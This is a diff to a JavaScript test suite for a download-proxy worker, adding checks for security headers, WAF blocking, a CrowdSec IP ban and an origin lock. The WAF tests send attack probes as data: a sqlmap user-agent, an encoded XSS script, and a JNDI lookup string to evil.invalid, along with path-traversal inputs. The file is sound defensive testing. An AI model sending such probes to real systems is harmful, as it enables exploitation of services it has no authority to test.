@@ -45,7 +45,7 @@ async function call(path, method = 'GET') {
 let res = await call('/health');
 assert.equal(res.status, 200);
 assert.equal(res.headers.get('x-content-type-options'), 'nosniff');
-assert.equal(res.headers.get('content-security-policy'), "default-src 'none'");
+assert.equal(res.headers.get('content-security-policy'), "default-src 'none'; frame-ancestors 'none'");
 assert.deepEqual(await res.json(), { service: 'autodownloader-r2', ok: true });
 
 // 2. Method enforcement
@@ -88,4 +88,30 @@ for (const bad of ['/v2/packages/..%2Fsecret.txt', '/v2/packages/sub%2Ffile.zip'
   assert.ok(res.status === 400 || res.status === 404, `Expected 400/404 for ${bad}, got ${res.status}`);
 }
 
-console.log('PASS R2 update & engine proxy worker checks');
+// 7. Hardened security headers (HSTS + Permissions-Policy + X-Frame-Options)
+res = await call('/health');
+assert.match(res.headers.get('strict-transport-security') || '', /max-age=31536000/);
+assert.match(res.headers.get('permissions-policy') || '', /camera=\(\)/);
+assert.equal(res.headers.get('x-frame-options'), 'DENY');
+
+// 8. Edge L7 WAF blocks exploit scanners and injection probes
+res = await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/v2/latest.json', { headers: { 'user-agent': 'sqlmap/1.8' } }), env);
+assert.equal(res.status, 403, 'Scanner UA must be blocked with 403');
+res = await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/v2/latest.json?probe=%3Cscript%3Ealert(1)%3C/script%3E'), env);
+assert.equal(res.status, 403, 'XSS query probe must be blocked with 403');
+res = await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/v2/latest.json', { headers: { 'user-agent': '${jndi:ldap://evil.invalid/x}' } }), env);
+assert.equal(res.status, 403, 'JNDI probe must be blocked with 403');
+
+// 9. CrowdSec KV Bouncer blocks listed attacker IP
+const csEnv = { ...env, CROWDSEC_KV: { async get(k) { return k === '198.51.100.99' ? 'ban' : null; } } };
+res = await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/v2/latest.json', { headers: { 'cf-connecting-ip': '198.51.100.99' } }), csEnv);
+assert.equal(res.status, 403, 'CrowdSec banned IP must be rejected with 403');
+
+// 10. SafeLine Origin Lock rejects direct origin bypass while allowing /health and valid gateway header
+const slEnv = { ...env, SAFELINE_ORIGIN_SECRET: 'r2-safeline-origin-lock-test-secret-987654' };
+assert.equal((await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/health'), slEnv)).status, 200);
+assert.equal((await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/v2/latest.json'), slEnv)).status, 403);
+assert.equal((await worker.fetch(new Request('https://autodownloader-r2.example.workers.dev/v2/latest.json', { headers: { 'x-safeline-origin-secret': slEnv.SAFELINE_ORIGIN_SECRET } }), slEnv)).status, 200);
+
+console.log('PASS R2 update & engine proxy worker checks (including HSTS, Edge L7 WAF, CrowdSec bouncer, and SafeLine origin-lock)');
+
